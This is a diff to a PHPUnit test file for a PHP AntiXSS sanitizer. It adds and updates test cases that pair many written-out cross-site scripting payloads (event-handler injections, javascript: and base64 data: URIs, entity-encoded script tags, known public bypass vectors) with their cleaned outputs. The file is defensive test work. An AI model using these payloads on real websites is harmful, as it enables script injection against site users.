@@ -31,6 +31,89 @@ final class XssTest extends \PHPUnit\Framework\TestCase
         }
     }
 
+    public function testRunOfLeadingBomsIsRemovedInOnePass()
+    {
+        // "UTF8::remove_bom()" removes only one BOM of each kind per call: a run of them needed one (full) pass per
+        // BOM (100 of them: RuntimeException), and the passes multiplied in nested attribute values
+        $boms = [
+            "\xC3\xAF\xC2\xBB\xC2\xBF", // UTF-8 BOM as "WINDOWS-1252"
+            "  \xC3\xBE\xC3\xBF", // UTF-32 (BE) BOM as "WINDOWS-1252"
+            "\xC3\xBE\xC3\xBF", // UTF-16 (BE) BOM as "WINDOWS-1252"
+            "\xC3\xBF\xC3\xBE", // UTF-16 (LE) BOM as "WINDOWS-1252"
+        ];
+
+        // the same BOM again and again + all of them, also in the reversed order of "UTF8::remove_bom()"
+        $chains = $boms;
+        $chains[] = \implode('', $boms);
+        $chains[] = \implode('', \array_reverse($boms));
+
+        foreach ($chains as $chain) {
+            $run = \str_repeat($chain, 150);
+
+            // harmless: nothing is changed
+            foreach ([$run, $run . 'hello <b>world</b>', '<i title="' . $run . 'hello">world</i>'] as $input) {
+                $antiXss = new AntiXSS();
+                static::assertSame($input, $antiXss->xss_clean($input), 'testing: ' . $input);
+                static::assertFalse($antiXss->isXssFound(), 'testing: ' . $input);
+            }
+
+            // only the leading BOMs are removed
+            $antiXss = new AntiXSS();
+            static::assertSame('hello' . $run, $antiXss->xss_clean($run . '<script>alert(1)</script>hello' . $run));
+            static::assertTrue($antiXss->isXssFound());
+        }
+    }
+
+    public function testRemoveBomIsTheVendorMethodRepeatedUntilNothingChanges()
+    {
+        $method = new \ReflectionMethod(AntiXSS::class, '_remove_bom');
+        if (\PHP_VERSION_ID < 80100) {
+            $method->setAccessible(true);
+        }
+        $antiXss = new AntiXSS();
+
+        $parts = [
+            "\xEF\xBB\xBF", // UTF-8 BOM
+            "\xC3\xAF\xC2\xBB\xC2\xBF", // UTF-8 BOM as "WINDOWS-1252"
+            "\x00\x00\xFE\xFF", // UTF-32 (BE) BOM
+            "  \xC3\xBE\xC3\xBF", // UTF-32 (BE) BOM as "WINDOWS-1252"
+            "\xFF\xFE\x00\x00", // UTF-32 (LE) BOM
+            "\xC3\xBF\xC3\xBE  ", // UTF-32 (LE) BOM as "WINDOWS-1252"
+            "\xFE\xFF", // UTF-16 (BE) BOM
+            "\xC3\xBE\xC3\xBF", // UTF-16 (BE) BOM as "WINDOWS-1252"
+            "\xFF\xFE", // UTF-16 (LE) BOM
+            "\xC3\xBF\xC3\xBE", // UTF-16 (LE) BOM as "WINDOWS-1252"
+            // no BOM
+            '',
+            ' ',
+            "\x00",
+            "\xC3",
+            'a',
+        ];
+
+        foreach ($parts as $first) {
+            foreach ($parts as $second) {
+                foreach ($parts as $third) {
+                    foreach (['', 'a', $first] as $fourth) {
+                        $str = $first . $second . $third . $fourth;
+
+                        $expected = $str;
+                        do {
+                            $expectedBefore = $expected;
+                            $expected = UTF8::remove_bom($expected);
+                        } while ($expectedBefore !== $expected);
+
+                        static::assertSame($expected, $method->invoke($antiXss, $str), 'testing: ' . \bin2hex($str));
+                    }
+                }
+            }
+        }
+
+        static::assertSame('', $method->invoke($antiXss, ''));
+        static::assertSame('a' . $parts[1], $method->invoke($antiXss, 'a' . $parts[1]));
+        static::assertSame('a', $method->invoke($antiXss, \str_repeat($parts[1] . $parts[9], 50000) . 'a'));
+    }
+
     public function testEvilTagFollowedByNonSpaceWhitespaceIsEncoded()
     {
         $tags = ['style', 'svg', 'math', 'frameset', 'STYLE'];
@@ -52,6 +135,64 @@ final class XssTest extends \PHPUnit\Framework\TestCase
         $xss = new AntiXSS();
         static::assertSame("a < b\tand c", $xss->xss_clean("a < b\tand c"));
         static::assertFalse($xss->isXssFound());
+    }
+
+    public function testControlCharactersAreHandledTheSameWithoutMbstring()
+    {
+        // INFO: without "ext-mbstring", "UTF8::replace_diamond_question_mark()" also deletes the control characters
+        //       (via "UTF8::clean()"); PHPUnit itself needs the extension, so "portable-utf8" is switched to its
+        //       code path without it here
+        UTF8::checkForSupport();
+        $setMbstringSupport = \Closure::bind(
+            static function (bool $mbstringSupport): bool {
+                $mbstringSupportOld = UTF8::$SUPPORT['mbstring'];
+                UTF8::$SUPPORT['mbstring'] = $mbstringSupport;
+
+                return $mbstringSupportOld;
+            },
+            null,
+            UTF8::class
+        );
+
+        $testArray = [
+            // "form feed" is whitespace in HTML
+            "<img\fsrc=x\fonerror=print()>"     => "<img\n>",
+            "<details\fopen\fontoggle=print()>" => "<details\nopen\n>",
+            "<b\fonmouseover=print()>x</b>"     => "<b\n>x</b>",
+            "<p\fstyle=\"top:0\">x</p>"         => "<p\n>x</p>",
+            "<form\f\">foo"                     => "&lt;form\n\"&gt;foo",
+            "<style\f\">*{color:red}</style>"   => "&lt;style\n\"&gt;*{color:red}&lt;/style&gt;",
+            "<iframe\r\f\">"                    => "&lt;iframe\n\"&gt;",
+            // "form feed" and "vertical tab" are whitespace in JavaScript
+            "x\fdocument.cookie"                => "x\n",
+            "x\x0Bdocument.cookie"              => "x\t",
+            // a control character after a numeric character reference without ";"
+            "<a href=\"&#x20\x01data:text/html;base64,PHNjcmlwdD5wcmludCgpPC9zY3JpcHQ+\">x</a>" => '<a href=" PHNjcmlwdD5wcmludCgpPC9zY3JpcHQ+">x</a>',
+            "<a href=\"javascript&#x3a\x0Bfetch(1)\">x</a>"                                     => '<a href="(1)">x</a>',
+            "<a href=\"javascript&#x3a\x01fetch(1)\">x</a>"                                     => '<a href="(1)">x</a>',
+        ];
+
+        $mbstringSupportOld = $setMbstringSupport(false);
+
+        try {
+            // with and without "ext-mbstring"
+            foreach ([false, $mbstringSupportOld] as $mbstringSupport) {
+                $setMbstringSupport($mbstringSupport);
+
+                foreach ($testArray as $before => $after) {
+                    $antiXss = new AntiXSS();
+                    static::assertSame($after, $antiXss->xss_clean($before), 'testing: ' . \json_encode($before));
+                    static::assertTrue($antiXss->isXssFound(), 'testing: ' . \json_encode($before));
+                }
+
+                // plain text must stay untouched
+                $antiXss = new AntiXSS();
+                static::assertSame("foo\r\f<b>bar</b> \x0B baz", $antiXss->xss_clean("foo\r\f<b>bar</b> \x0B baz"));
+                static::assertFalse($antiXss->isXssFound());
+            }
+        } finally {
+            $setMbstringSupport($mbstringSupportOld);
+        }
     }
 
     public function testNoXss()
@@ -254,13 +395,62 @@ final class XssTest extends \PHPUnit\Framework\TestCase
         static::assertTrue($antiXss->isXssFound());
     }
 
+    public function testEncodedScriptTagWithEncodedCharsInTheTagName()
+    {
+        // a browser decodes e.g. a "srcdoc"-attribute once, so that "&lt;scr&#105;pt&gt;" is a script-tag there
+        $testArray = [
+            '<b>Hello</b> &lt;script&gt;x'                                   => '<b>Hello</b> x',
+            '<b>Hello</b> &lt;scr&#105;pt&gt;x'                              => '<b>Hello</b> &gt;x',
+            '<b>Hello</b> &lt;scr&#105pt&gt;x'                               => '<b>Hello</b> &gt;x',
+            '<b>Hello</b> &lt;scr&#0073;pt&gt;x'                             => '<b>Hello</b> &gt;x',
+            '<b>Hello</b> &lt;scr&#x69pt&gt;x'                               => '<b>Hello</b> &gt;x',
+            '<b>Hello</b> &lt;&#x53;cript&gt;x'                              => '<b>Hello</b> &gt;x',
+            '<b>Hello</b> &lt;&#X0073;cript >x'                              => '<b>Hello</b>  >x',
+            '<b>Hello</b> &#60;&#115;&#99;&#114;&#105;&#112;&#116;&#62;x'    => '<b>Hello</b> &#62;x',
+            '<b>Hello</b> &#x3c;&#x73;&#x63;&#x72;&#x69;&#x70;&#x74;&#x3e;x' => '<b>Hello</b> &#x3e;x',
+            '<b>Hello</b> &lt;scr&#105;pt&gt;x&lt;/scr&#x69;pt&gt;'          => '<b>Hello</b> &gt;x&gt;',
+            '<b>Hello</b> &lt;scr&lt;script&#105;pt&gt;x'                    => '<b>Hello</b> &gt;x',
+            '<b>Hello</b> &lt;scr&lt;scr&#105;pt&#105;pt&gt;x'               => '<b>Hello</b> &gt;x',
+        ];
+
+        foreach ($testArray as $before => $after) {
+            $antiXss = new AntiXSS();
+
+            static::assertSame($after, $antiXss->xss_clean($before), 'testing: ' . $before);
+            static::assertTrue($antiXss->isXssFound(), 'testing: ' . $before);
+        }
+
+        // no false-positive for other chars or other tag names
+        $testArray = [
+            '<b>Hello</b> &lt;scr&#1050;pt&gt;x',
+            '<b>Hello</b> &lt;&#x53cript&gt;x',
+            '<b>Hello</b> &lt;scr&#105;pts&gt; and &lt;scr&#105;be&gt;',
+            '<b>Hello</b> scr&#105;pt&gt; and &#115;cript',
+            '<b>5 &#8364;</b> &lt; 10 &#8364; &#38; &lt;b&gt;',
+        ];
+
+        foreach ($testArray as $test) {
+            $antiXss = new AntiXSS();
+
+            static::assertSame($test, $antiXss->xss_clean($test), 'testing: ' . $test);
+            static::assertFalse($antiXss->isXssFound(), 'testing: ' . $test);
+        }
+
+        // the same for a tag name from "addNeverAllowedStrAfterwards()"
+        $antiXss = new AntiXSS();
+        $antiXss->addNeverAllowedStrAfterwards(['&lt;my-tag1&gt;']);
+
+        static::assertSame('<b>Hello</b>  &gt;x', $antiXss->xss_clean('<b>Hello</b> &lt;MY&#x2D;t&#65;g&#49; &gt;x'));
+        static::assertTrue($antiXss->isXssFound());
+    }
+
     public function testRemoveAddEvents()
     {
         // init
         $antiXss = new AntiXSS();
 
         $testArray = [
-            '<x 1=">" onxxx=1 onAbort="alert(\'foo\');" (text outside tag)' => '<x 1=">"  onAbort="alert&#40;\'foo\'&#41;;" (text outside tag)',
+            '<x 1=">" onxxx=1 onAbort="alert(\'foo\');" (text outside tag)' => '&lt;x 1=">"  onAbort="alert&#40;\'foo\'&#41;;" (text outside tag)',
         ];
 
         $antiXss->removeNeverAllowedOnEventsAfterwards(['onAbort']); // allow
@@ -274,12 +464,44 @@ final class XssTest extends \PHPUnit\Framework\TestCase
         // ---
 
         $testArray = [
-            '<x foo="+ - & ? ! ö ä ? `" 1=">" onxxx=1 onAbort="alert(\'foo\');" (text outside tag)' => '<x foo="+ - & ? ! ö ä ? `" 1=">"   (text outside tag)',
+            '<x foo="+ - & ? ! ö ä ? `" 1=">" onxxx=1 onAbort="alert(\'foo\');" (text outside tag)' => '&lt;x foo="+ - & ? ! ö ä ? `" 1=">"   (text outside tag)',
         ];
 
         foreach ($testArray as $before => $after) {
             static::assertSame($after, $antiXss->xss_clean($before), 'testing: ' . $before);
         }
+    }
+
+    public function testAllowedEventDoesNotHideOtherEventsFromTheFallback()
+    {
+        // more than 10000 event handlers: the conservative fallback of the structural event handler filter is used,
+        // and 'onabort="' (text inside of the title) must not keep the rest of the tag as "its value"
+        $testArray = [
+            '<p title=\' onabort="\' ongesturestart=print() ' . \str_repeat('onx=1 ', 10001) . '>x</p>',
+            '<p title=" ONABORT = \'" ongesturestart=print() ' . \str_repeat('onx=1 ', 10001) . '>x</p>',
+            '<p title=\' onabort="\'' . \str_repeat('><b ongesturestart=print()', 10001) . '>x</p>',
+        ];
+
+        foreach ($testArray as $before) {
+            $antiXss = new AntiXSS();
+            $antiXss->removeNeverAllowedOnEventsAfterwards(['onAbort']); // allow
+
+            $after = $antiXss->xss_clean($before);
+
+            static::assertFalse(\stripos($after, 'ongesturestart'), 'testing: ' . \substr($before, 0, 50));
+            static::assertFalse(\stripos($after, 'onx='), 'testing: ' . \substr($before, 0, 50));
+            static::assertNotFalse(\stripos($after, 'onabort'), 'testing: ' . \substr($before, 0, 50));
+            static::assertTrue($antiXss->isXssFound(), 'testing: ' . \substr($before, 0, 50));
+        }
+
+        // the allowed event itself is still kept by the fallback, but not a longer name that only starts with it
+        $antiXss = new AntiXSS();
+        $antiXss->removeNeverAllowedOnEventsAfterwards(['onAbort']); // allow
+
+        static::assertSame(
+            '<x ' . \str_repeat(' ', 10001) . 'onabort=1 OnAbort = 2 >',
+            $antiXss->xss_clean('<x ' . \str_repeat('onfoo=1 ', 10001) . 'onabort=1 OnAbort = 2 onabortx=3>')
+        );
     }
 
     public function testCustomNeverAllowedOnEventsAfterwards()
@@ -496,11 +718,60 @@ final class XssTest extends \PHPUnit\Framework\TestCase
         // ---
 
         $testArray = [
-            '<!-- <x 1=">" onxxx=1 onAbort="alert(\'foo\');" (text outside tag) -->' => '&lt;!-- <x 1=">"   (text outside tag) --&gt;',
+            '<!-- <x 1=">" onxxx=1 onAbort="alert(\'foo\');" (text outside tag) -->' => '&lt;!-- &lt;x 1=">"   (text outside tag) --&gt;',
         ];
         foreach ($testArray as $before => $after) {
             static::assertSame($after, $antiXss->xss_clean($before), 'testing: ' . $before);
         }
+    }
+
+    /**
+     * Without a "-->", the comment regex scanned from every "<!--" to the end of the string (quadratic).
+     *
+     * INFO: the PCRE JIT hides the runtime and a pattern is compiled only once per process, so this needs a fresh
+     *       process
+     *
+     * @runInSeparateProcess
+     *
+     * @preserveGlobalState disabled
+     *
+     * @return void
+     */
+    #[\PHPUnit\Framework\Attributes\RunInSeparateProcess]
+    #[\PHPUnit\Framework\Attributes\PreserveGlobalState(false)]
+    public function testUnclosedHtmlCommentsWithoutPcreJit()
+    {
+        $originalJit = \ini_get('pcre.jit');
+        \ini_set('pcre.jit', '0');
+
+        // INFO: the output is the same as before
+        $testArray = [
+            '<!-- a --><!-- b'                   => '&lt;!-- a --&gt;&lt;!-- b',
+            '<!-- a --> x <!-- b --> <!-- c > d' => '&lt;!-- a --&gt; x &lt;!-- b --&gt; &lt;!-- c > d',
+            '<!-- a <!-- b --> c --> <!--'       => '&lt;!-- a &lt;!-- b --&gt; c --> &lt;!--',
+            "<!-- a\n--><!--\n"                  => "&lt;!-- a\n--&gt;&lt;!--\n",
+            '<!--><!--->'                        => '&lt;!-->&lt;!---&gt;',
+        ];
+
+        try {
+            $outputs = [];
+            foreach ($testArray as $before => $after) {
+                $outputs[$before] = (new AntiXSS())->xss_clean($before);
+            }
+
+            // 100 KB (took ~52 seconds before, 49 KB ~13 seconds)
+            $antiXss = new AntiXSS();
+            $start = \microtime(true);
+            $output = $antiXss->xss_clean(\str_repeat('<!--', 25000) . ' >');
+            $duration = \microtime(true) - $start;
+        } finally {
+            \ini_set('pcre.jit', (string) $originalJit);
+        }
+
+        static::assertSame($testArray, $outputs);
+        static::assertSame(\str_repeat('&lt;!--', 25000) . ' >', $output);
+        static::assertTrue($antiXss->isXssFound());
+        static::assertLessThan(5.0, $duration);
     }
 
     public function testXssCleanStringWith3bytes()
@@ -545,7 +816,7 @@ final class XssTest extends \PHPUnit\Framework\TestCase
             '&lt;meta name="viewport" content="width=device-width, initial-scale=1.0, minimal-ui"&gt;'                            => '&lt;meta name="viewport" content="width=device-width, initial-scale=1.0, minimal-ui"&gt;',
             '<link href="//fonts.googleapis.com/css?family=Open+Sans" rel="stylesheet" type="text/css"/>'                         => '&lt;link href="//fonts.googleapis.com/css?family=Open+Sans" rel="stylesheet" type="text/css"/&gt;',
             '<script src="//ajax.googleapis.com/ajax/libs/jquery/2.1.3/jquery.min.js"></script>'                                  => '[removed][removed]',
-            '<!--[if lt IE 9]><script src="http://moelleken.org/vendor/bower/nwmatcher/src/nwmatcher.js"></script><![endif]-->'   => '&lt;!--[if lt IE 9]>[removed][removed]<![endif]--&gt;',
+            '<!--[if lt IE 9]><script src="http://moelleken.org/vendor/bower/nwmatcher/src/nwmatcher.js"></script><![endif]-->'   => '&lt;!--[if lt IE 9]>[removed][removed]&lt;![endif]--&gt;',
             "Hello, i try to <script>alert('Hack');</script> your site"                                                           => 'Hello, i try to [removed] your site',
             'Simple clean string'                                                                                                 => 'Simple clean string',
             "Hello, i try to <script>alert('Hack')</script> your site"                                                            => 'Hello, i try to [removed] your site',
@@ -620,6 +891,51 @@ final class XssTest extends \PHPUnit\Framework\TestCase
         static::assertTrue($antiXss->isXssFound());
     }
 
+    /**
+     * A "<" as the last char of the result opens a tag, if the page prints something that starts with a tag
+     * name directly behind it, e.g. a second cleaned string: both are harmless alone, so it was kept and
+     * "Anna <" . "script src=//example.com/x.js>" did form a script tag.
+     */
+    public function testLessThanAtTheEndIsEncoded()
+    {
+        $antiXss = new AntiXSS();
+
+        $firstName = $antiXss->xss_clean('Anna <');
+        static::assertSame('Anna &lt;', $firstName);
+        static::assertTrue($antiXss->isXssFound());
+
+        $initial = $antiXss->xss_clean('script src=//example.com/x.js>');
+        static::assertSame('script src=//example.com/x.js>', $initial);
+        static::assertSame('Anna &lt;script src=//example.com/x.js>', $firstName . $initial);
+
+        // ... also alone, behind a tag and if it's only left at the end by the cleaning
+        foreach (
+            [
+                '<'                             => '&lt;',
+                '<b>Anna</b><'                  => '<b>Anna</b>&lt;',
+                'Anna <onload'                  => 'Anna &lt;',
+                'a<<script>x</script>'          => 'a&lt;',
+                "<script>x</script>Anna <\x00" => 'Anna &lt;',
+            ] as $input => $expected
+        ) {
+            static::assertSame($expected, $antiXss->xss_clean($input), 'testing: ' . $input);
+            static::assertTrue($antiXss->isXssFound(), 'testing: ' . $input);
+        }
+
+        // ... and in every string of an array
+        static::assertSame(
+            ['Anna &lt;', 'script src=//example.com/x.js>'],
+            $antiXss->xss_clean(['Anna <', 'script src=//example.com/x.js>'])
+        );
+        static::assertTrue($antiXss->isXssFound());
+
+        // no tag: the "<" is not the last char or it's already encoded
+        foreach (['1 < 2', 'Anna < ', "Anna <\n", 'Anna &lt;', 'Anna %3C', '< 1 year'] as $input) {
+            static::assertSame($input, $antiXss->xss_clean($input), 'testing: ' . $input);
+            static::assertFalse($antiXss->isXssFound(), 'testing: ' . $input);
+        }
+    }
+
     public function testXssClean()
     {
         $harm_string = "Hello, i try to <script>alert('Hack');</script> your site";
@@ -657,7 +973,7 @@ final class XssTest extends \PHPUnit\Framework\TestCase
       </div>',
             '<img/src=">" onerror=alert(1)>
       <button/a=">" autofocus onfocus=alert&#40;1&#40;></button>
-      <button a=">" autofocus onfocus=alert&#40;1&#40;>' => '<img/>" =alert&#40;1&#41;>
+      <button a=">" autofocus onfocus=alert&#40;1&#40;>' => '<img/src=">">
       &lt;button/a="&gt;" autofocus >&lt;/button&gt;
       &lt;button a="&gt;" autofocus >', // autofocus trick | https://html5sec.org/#7
             'http://vulnerable.info/poc/poc.php?foo=%3Csvg%3E%3Cscript%3E/%3C1/%3Ealert(document.domain)%3C/script%3E%3C/svg%3E'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                        => 'http://vulnerable.info/poc/poc.php?foo=&lt;svg&gt;&lt;/svg&gt;',
@@ -665,7 +981,7 @@ final class XssTest extends \PHPUnit\Framework\TestCase
             'Location: https://www.google.com%3a443%2fcse%2ftools%2fcreate_onthefly%3b%3c%2ftextarea%3e%3csvg%2fonload%3dalert%28document%2edomain%29%3e%3b%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                           => 'Location: https://www.google.com:443/cse/tools/create_onthefly;&lt;/textarea&gt;&lt;svg/&gt;;/../../../../../../../../../../../../../../', // Google XSS in IE | 2015: http://blog.bentkowski.info/2015/04/xss-via-host-header-cse.html
             'Location: http://example.jp:xyz%27onclick%3D%27a%5Cu006c%5Cu0065%5Cu0072t(1)%27/2.php'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                     => 'Location: http://example.jp:xyz\'=\'alert&#40;1&#41;\'/2.php',
             '<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink"><feImage> <set attributeName="xlink:href" to="data:image/svg+xml;charset=utf-8;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciPjxzY3JpcHQ+YWxlcnQoMSk8L3NjcmlwdD48L3N2Zz4NCg=="/></feImage> </svg>'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                         => '&lt;svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink"&gt;<feImage> <set attributeName="xlink:href" to="PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciPjxzY3JpcHQ+YWxlcnQoMSk8L3NjcmlwdD48L3N2Zz4NCg=="/></feImage> &lt;/svg&gt;', // SVG-XSS | https://html5sec.org/#95
-            '<a target="_blank" href="data:text/html;BASE64youdummy,PHNjcmlwdD5hbGVydCh3aW5kb3cub3BlbmVyLmRvY3VtZW50LmRvY3VtZW50RWxlbWVudC5pbm5lckhUTUwpPC9zY3JpcHQ+">clickme in firefox</a><a/\'\'\' target="_blank" href=data:text/html;;base64,PHNjcmlwdD5hbGVydChvcGVuZXIuZG9jdW1lbnQuYm9keS5pbm5lckhUTUwpPC9zY3JpcHQ+>firefox11</a>'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                               => '<a target="_blank" href="PHNjcmlwdD5hbGVydCh3aW5kb3cub3BlbmVyLmRvY3VtZW50LmRvY3VtZW50RWxlbWVudC5pbm5lckhUTUwpPC9zY3JpcHQ+">clickme in firefox</a><a/\'\'\' target="_blank">firefox11</a>', // data: URI with base64 encoding bypass exploiting Firefox | 2012: https://bugzilla.mozilla.org/show_bug.cgi?id=255107
+            '<a target="_blank" href="data:text/html;BASE64youdummy,PHNjcmlwdD5hbGVydCh3aW5kb3cub3BlbmVyLmRvY3VtZW50LmRvY3VtZW50RWxlbWVudC5pbm5lckhUTUwpPC9zY3JpcHQ+">clickme in firefox</a><a/\'\'\' target="_blank" href=data:text/html;;base64,PHNjcmlwdD5hbGVydChvcGVuZXIuZG9jdW1lbnQuYm9keS5pbm5lckhUTUwpPC9zY3JpcHQ+>firefox11</a>'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                               => '<a target="_blank" href="PHNjcmlwdD5hbGVydCh3aW5kb3cub3BlbmVyLmRvY3VtZW50LmRvY3VtZW50RWxlbWVudC5pbm5lckhUTUwpPC9zY3JpcHQ+">clickme in firefox</a><a/ target="_blank">firefox11</a>', // data: URI with base64 encoding bypass exploiting Firefox | 2012: https://bugzilla.mozilla.org/show_bug.cgi?id=255107
             'http://securitee.tk/files/chrome_xss.php?a=<script>void(\'&b=\');alert(1);</script>'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                       => 'http://securitee.tk/files/chrome_xss.php?a=', // Bypassing Chrome’s Anti-XSS filter | 2012: http://blog.securitee.org/?p=37
             'with(document)body.appendChild(createElement(\'iframe onload=&#97&#108&#101&#114&#116(1)>\')),body.innerHTML+=\'\''                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                        => 'with(document)body(createElement(\'iframe =alert&#40;1&#41;>\')),body+=\'\'', // IE11 in IE8 docmode #mxss | https://twitter.com/0x6D6172696F/status/626379000181596160
             'http://www.nowvideo.sx/share.php?id=foobar&title=\'\';with(document)body.appendChild(createElement(\\\'iframe onload =&#97&#108&#101&#114&#116(1)>\\\')),body.innerHTML+=\\\'\\\'//\\\';with(document)body.appendChild(createElement(\\\'iframe onload=&#97&#108&#101&#114&#116(1)>\\\')),body.innerHTML+=\\\'\\\'//";with(document)body.appendChild(createElement(\\\'iframe onload=&#97&#108&#101&#114&#116(1)>\\\')),body.innerHTML+=\\\'\\\'//\";with(document)body.appendChild(createElement(\\\'iframe onload=&#97&#108&#101&#114&#116(1)>\\\')),body.innerHTML+=\\\'\\\'//--></SCRIPT>">\'><SCRIPT>with(document)body.appendChild(createElement(\\\'iframe onload=&#97&#108&#101&#114&#116(1)>\\\')),body.innerHTML+=\\\'\\\'</SCRIPT>=&{}'                                                                                                                         => "http://www.nowvideo.sx/share.php?id=foobar&title='';with(document)body(createElement(\'iframe  =alert&#40;1&#41;>\')),body+=\'\'//\';with(document)body(createElement(\'iframe =alert&#40;1&#41;>\')),body+=\'\'//\";with(document)body(createElement(\'iframe =alert&#40;1&#41;>\')),body+=\'\'//\\\";with(document)body(createElement(\'iframe =alert&#40;1&#41;>\')),body+=\'\'//-->\">'>\')),body+=\'\'=&{}",
@@ -694,7 +1010,7 @@ final class XssTest extends \PHPUnit\Framework\TestCase
             '<a href="data:　, &lt &NewLine; script &gt alert(1) &lt /script &gt ">CLICK'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                => '<a href="">CLICK', // FF45 | 2016 | https://twitter.com/0x6D6172696F/status/716364272889176064
             'http://www.wolframalpha.com/input/?i=1&n=%22%3E%3Cscript%20src=//3237054390/1%3E'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                          => 'http://www.wolframalpha.com/input/?i=1&n=">', // 2015 | https://twitter.com/brutelogic/status/671740844450426880
             '<svg onload=1?alert(9):0>'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                 => '&lt;svg &gt;', // 2015 | https://twitter.com/brutelogic/status/669852435209416704
-            '<style>@KeyFrames x{</style><div style=animation-name:x onanimationstart=alert(1)> <'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                      => '&lt;style&gt;@KeyFrames x{&lt;/style&gt;<div  > <', // Chrome | 2016 | https://twitter.com/0x6D6172696F/status/669183179165720576
+            '<style>@KeyFrames x{</style><div style=animation-name:x onanimationstart=alert(1)> <'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                      => '&lt;style&gt;@KeyFrames x{&lt;/style&gt;<div  > &lt;', // Chrome | 2016 | https://twitter.com/0x6D6172696F/status/669183179165720576
             '<style>:target{zoom:2;transition:1s}</style><div id=x ontransitionend=alert(1)>'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                           => '&lt;style&gt;:target{zoom:2;transition:1s}&lt;/style&gt;<div id=x >', // https://twitter.com/cgvwzq/status/684316889221337088
             '<brute contenteditable onblur=alert(1)>lose focus!<brute onclick=alert(1)>click this!<brute oncopy=alert(1)>copy this!<brute oncontextmenu=alert(1)>right click this!<brute oncut=alert(1)>copy this!<brute ondblclick=alert(1)>double click this!<brute ondrag=alert(1)>drag this!<brute contenteditable onfocus=alert(1)>focus this!<brute contenteditable oninput=alert(1)>input here!<brute contenteditable onkeydown=alert(1)>press any key!<brute contenteditable onkeypress=alert(1)>press any key!<brute contenteditable onkeyup=alert(1)>press any key!<brute onmousedown=alert(1)>click this!<brute onmousemove=alert(1)>hover this!<brute onmouseout=alert(1)>hover this!<brute onmouseover=alert(1)>hover this!<brute onmouseup=alert(1)>click this!<brute contenteditable onpaste=alert(1)>paste here!<brute style=font-size:500px onmouseover=alert(1)>0000' => '<brute contenteditable >lose focus!<brute >click this!<brute >copy this!<brute >right click this!<brute >copy this!<brute >double click this!<brute >drag this!<brute contenteditable >focus this!<brute contenteditable >input here!<brute contenteditable >press any key!<brute contenteditable >press any key!<brute contenteditable >press any key!<brute >click this!<brute >hover this!<brute >hover this!<brute >hover this!<brute >click this!<brute contenteditable >paste here!<brute  >0000', // 2015 | http://brutelogic.com.br/blog/agnostic-event-handlers/
             '<x contextmenu=">"><acronym%0Cx=""%09oncut+=%09d=document;a=d.createElement("a");a.href="img/hacked1.jpg";a.download="open.me";d.body.appendChild(a);a.click()+><option><input type=submit>'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                               => '<x contextmenu=">"><acronym x=""%09+=%09d=document;a=d.createElement("a");a.href="img/hacked1.jpg";a.download="open.me";d.body(a);a.click()+><option>&lt;input type=submit&gt;', // http://brutelogic.com.br/webgun/
@@ -706,7 +1022,7 @@ final class XssTest extends \PHPUnit\Framework\TestCase
             '<form id="test"></form><button form="test" formaction="javascript:alert(1)">X</button>'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                    => '&lt;form id="test"&gt;&lt;/form&gt;&lt;button  &gt;X&lt;/button&gt;',
             '<input onfocus=write(1) autofocus>'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                        => '&lt;input  autofocus&gt;',
             '<input onblur=write(1) autofocus><input autofocus>'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                        => '&lt;input  autofocus&gt;&lt;input autofocus&gt;',
-            '<video poster=javascript:alert(1)//></video>'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                              => '&lt;video //&gt;&lt;/video&gt;',
+            '<video poster=javascript:alert(1)//></video>'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                              => '&lt;video /&gt;&lt;/video&gt;',
             '<Video> <source onerror = "javascript: alert (XSS)">'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                      => '&lt;Video&gt; &lt;source &gt;',
             '<body onscroll=alert(1)><br><br><br><br><br><br>...<br><br><br><br><input autofocus>'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                      => '&lt;body &gt;<br><br><br><br><br><br>...<br><br><br><br>&lt;input autofocus&gt;',
             '<form id=test onforminput=alert(1)><input></form><button form=test onformchange=alert(2)>X</button>'                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                       => '&lt;form id=test &gt;&lt;input&gt;&lt;/form&gt;&lt;button  &gt;X&lt;/button&gt;',
@@ -720,16 +1036,16 @@ final class XssTest extends \PHPUnit\Framework\TestCase
